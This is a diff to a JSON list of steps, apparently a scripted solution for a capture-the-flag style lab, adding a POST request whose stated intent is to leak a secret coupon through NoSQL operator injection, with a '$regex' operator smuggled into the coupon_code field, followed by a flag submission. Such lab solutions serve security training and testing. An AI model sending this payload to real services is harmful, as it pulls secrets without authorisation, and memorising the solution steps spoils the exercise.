@@ -34,5 +34,21 @@
   },
   {
     "submit_last_flag": true
+  },
+  {
+    "tool": "http_request",
+    "intent": "Leak a secret coupon via NoSQL operator injection.",
+    "use_token": true,
+    "args": {
+      "method": "POST",
+      "url": "http://gate:8080/community/api/v2/coupon/validate-coupon",
+      "headers": {
+        "Content-Type": "application/json"
+      },
+      "body": "{\"coupon_code\":{\"$regex\":\"^PB\"}}"
+    }
+  },
+  {
+    "submit_last_flag": true
   }
 ]
